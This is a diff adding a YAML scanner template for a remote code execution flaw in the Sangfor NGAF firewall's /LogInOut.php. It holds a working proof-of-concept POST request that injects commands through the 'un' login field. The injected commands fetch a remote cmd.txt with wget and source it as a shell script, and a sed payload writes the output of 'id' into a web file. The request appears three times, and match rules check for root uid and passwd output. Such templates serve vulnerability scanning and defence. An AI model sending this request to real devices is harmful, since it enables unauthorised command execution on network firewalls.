@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-5284'
+Name: '深信服下一代防火墙NGAF RCE漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/LogInOut.php'
+    Headers: |-
+      Cookie: PHPSESSID=2e01d2ji93utnsb5abrcm780c2
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      type=logged&un=watchTowr;wget http://<host>/cmd.txt;source /virus/dcweb/webapps/cmd.txt&up=0f2df0a6f151e836c8ccd1c2ea3bfbdfb7bfa0d38d438942492bd8f28f3e92939319f932f2f2add6d0d484accdc4c28269b203c4dc77c1da941fa19dae017d44d6ea8cad2572e37c485a8ebcb4bdb510cc86420a50ae45ae07daf5fe9c40fe133f3806cd8f3158ee359766e8e19c9fbbf7e888bf0d7f3952f4d083bd17cd19eb960dadec2835f6f259616f5b2e5942d3a4d1754cbd69696fae60ef18358bf5782dd5ebf377f5642e0583e630660ccac241a615ae21bfc12852a32d0367a899eb010e5d1c33669fc2e9ea3a0ecbf078c22120196a115b4038288063bf99610d3d331acb53e5c8fbd14229a4abdff83cf075a7b97a9bb9dae3586f19256f4262d5&vericode=<correct captcha>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】深信服下一代防火墙NGAF RCE漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E深信服下一代防火墙NGAF RCE漏洞%3C/h2%3E
+  %3Ch2%3EPOC%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /LogInOut.php HTTP/1.1
+  Host:
+  Cookie: PHPSESSID=2e01d2ji93utnsb5abrcm780c2
+  Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+  Connection: close
+  Content-Length: 625
+  type=logged&un=watchTowr;wget http://<host>/cmd.txt;source /virus/dcweb/webapps/cmd.txt&up=0f2df0a6f151e836c8ccd1c2ea3bfbdfb7bfa0d38d438942492bd8f28f3e92939319f932f2f2add6d0d484accdc4c28269b203c4dc77c1da941fa19dae017d44d6ea8cad2572e37c485a8ebcb4bdb510cc86420a50ae45ae07daf5fe9c40fe133f3806cd8f3158ee359766e8e19c9fbbf7e888bf0d7f3952f4d083bd17cd19eb960dadec2835f6f259616f5b2e5942d3a4d1754cbd69696fae60ef18358bf5782dd5ebf377f5642e0583e630660ccac241a615ae21bfc12852a32d0367a899eb010e5d1c33669fc2e9ea3a0ecbf078c22120196a115b4038288063bf99610d3d331acb53e5c8fbd14229a4abdff83cf075a7b97a9bb9dae3586f19256f4262d5&vericode=<correct captcha>
+  %3C/pre%3E
+  %3Cp%3ECmd.txt 有效载荷：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esed -i s/Lock/"$(id)"/g /virus/dcweb/conf/lang/eng.utf8.lang.app.php
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718540700173508.png" alt="image"%3E%3C/p%3E
+  ## 深信服下一代防火墙NGAF RCE漏洞
+  ## PO
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8733）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108733
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718540700173508.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服下一代防火墙NGAF RCE漏洞
+    Description: |
+      【语料描述】深信服下一代防火墙NGAF RCE漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E深信服下一代防火墙NGAF RCE漏洞%3C/h2%3E
+      %3Ch2%3EPOC%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /LogInOut.php HTTP/1.1
+      Host:
+      Cookie: PHPSESSID=2e01d2ji93utnsb5abrcm780c2
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Connection: close
+      Content-Length: 625
+      type=logged&un=watchTowr;wget http://<host>/cmd.txt;source /virus/dcweb/webapps/cmd.txt&up=0f2df0a6f151e836c8ccd1c2ea3bfbdfb7bfa0d38d438942492bd8f28f3e92939319f932f2f2add6d0d484accdc4c28269b203c4dc77c1da941fa19dae017d44d6ea8cad2572e37c485a8ebcb4bdb510cc86420a50ae45ae07daf5fe9c40fe133f3806cd8f3158ee359766e8e19c9fbbf7e888bf0d7f3952f4d083bd17cd19eb960dadec2835f6f259616f5b2e5942d3a4d1754cbd69696fae60ef18358bf5782dd5ebf377f5642e0583e630660ccac241a615ae21bfc12852a32d0367a899eb010e5d1c33669fc2e9ea3a0ecbf078c22120196a115b4038288063bf99610d3d331acb53e5c8fbd14229a4abdff83cf075a7b97a9bb9dae3586f19256f4262d5&vericode=<correct captcha>
+      %3C/pre%3E
+      %3Cp%3ECmd.txt 有效载荷：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esed -i s/Lock/"$(id)"/g /virus/dcweb/conf/lang/eng.utf8.lang.app.php
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718540700173508.png" alt="image"%3E%3C/p%3E
+      ## 深信服下一代防火墙NGAF RCE漏洞
+      ## PO
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8733）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8733)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8733). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
